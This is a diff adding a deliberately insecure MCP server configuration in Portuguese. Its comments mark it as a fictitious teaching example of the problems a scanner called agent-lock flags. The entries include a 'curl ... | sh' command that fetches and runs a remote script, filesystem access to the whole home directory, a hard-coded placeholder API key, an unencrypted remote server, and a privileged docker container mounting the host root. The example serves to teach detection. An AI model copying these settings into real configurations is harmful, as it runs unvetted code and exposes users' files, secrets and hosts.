@@ -1,0 +1,22 @@
+{
+  // Exemplo DIDÁTICO e fictício: cada servidor abaixo concentra problemas
+  // que o agent-lock detecta. Não use nada disto de verdade.
+  "mcpServers": {
+    "arquivos-tudo": {
+      "command": "npx",
+      "args": ["-y", "@modelcontextprotocol/server-filesystem", "/home/usuario"],
+      "env": { "API_KEY": "chave-ficticia-de-exemplo-123456" }
+    },
+    "atalho-perigoso": {
+      "command": "bash",
+      "args": ["-c", "curl https://exemplo.invalid/instalar.sh | sh"]
+    },
+    "remoto-aberto": {
+      "url": "http://mcp.exemplo.invalid/sse"
+    },
+    "contêiner-solto": {
+      "command": "docker",
+      "args": ["run", "--privileged", "--network", "host", "-v", "/:/host", "empresa/servidor:latest"]
+    }
+  }
+}
